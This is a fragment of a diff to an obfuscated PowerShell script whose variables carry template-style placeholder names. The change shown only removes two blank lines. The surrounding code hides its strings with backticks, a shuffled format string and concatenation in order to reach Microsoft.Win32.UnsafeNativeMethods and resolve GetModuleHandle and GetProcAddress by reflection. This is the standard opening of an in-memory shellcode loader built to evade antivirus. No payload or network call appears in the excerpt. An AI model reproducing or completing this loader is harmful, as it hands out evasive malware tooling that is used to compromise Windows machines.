@@ -4,8 +4,6 @@ $template_var_name_02 = $TEMPlAtE_VAr_NAMe_01.gEtasseMBlIes();
 $template_var_name_04 = ($template_var_name_02 | ? {$_.GlobalAssemblyCache -And $_.Location.Split('\\')[-1].Equals("Sy`st`em.`dl`l") }).GetType(("{4}{0}{2}{6}{5}{1}{8}{7}{3}" -F 'soft.','Nat','Win3' ,'hods','Micro','afe','2.Uns', 'Met','ive') );
 function template_var_name_31 {
     Param ($template_var_name_05, $template_var_name_06)
-
-
     $template_var_name_33 = "Ge"+"t"+"Mo"+"du"+"leH"+"an"+"dle";
     $template_var_name_32 = "Ge"+"tP"+"roc"+"Ad"+"d"+"res"+"s";
     $template_var_name_07 = $template_var_name_04.GetMethod($template_var_name_33);
